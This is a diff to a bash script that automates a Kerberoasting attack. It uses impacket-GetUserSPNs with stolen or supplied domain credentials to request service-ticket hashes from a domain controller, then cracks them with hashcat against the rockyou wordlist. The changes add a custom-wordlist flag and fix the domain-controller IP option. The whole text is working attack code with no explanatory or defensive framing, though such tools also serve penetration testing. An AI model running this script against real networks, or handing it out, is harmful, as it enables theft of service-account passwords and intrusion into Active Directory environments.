@@ -6,17 +6,18 @@ PASSWORD=""
 DC_IP=""
 OUTPUT_FILE="hash.txt"
 DEFAULT_WORDLIST="/usr/share/wordlists/rockyou.txt"
+WORDLIST=""
 
-
-while getopts "hd:u:p:i:" opt; 
+while getopts "hd:u:p:i:w:" opt; 
 do
 	case $opt in 
-		h) echo "Usage: $0 [-d Domain] [-u Username] [-p Password] [-i DC IP]"
+		h) echo "Usage: $0 [-d Domain] [-u Username] [-p Password] [-i DC IP] [-w wordlist]"
 		exit 1;;
 		d) DOMAIN="$OPTARG";;
 		u) USERNAME="$OPTARG";;
 		p) PASSWORD="$OPTARG";;
-		dc) DC_IP="$OPTARG";;
+		i) DC_IP="$OPTARG";;
+		w) WORDLIST="$OPTARG";;
 	esac
 done	
 
@@ -33,8 +34,12 @@ impacket-GetUserSPNs "$DOMAIN"/"$USERNAME":"$PASSWORD" -request -outputfile "$OU
 
 crack_hash() {
 
-	hashcat -m 13100 "$OUTPUT_FILE" "$DEFAULT_WORDLIST"
-
+	if [ -n "$WORDLIST" ]
+	then		
+		hashcat -m 13100 "$OUTPUT_FILE" "$WORDLIST"
+	else
+		hashcat -m 13100 "$OUTPUT_FILE" "$DEFAULT_WORDLIST"
+	fi
 }
 
 main() {
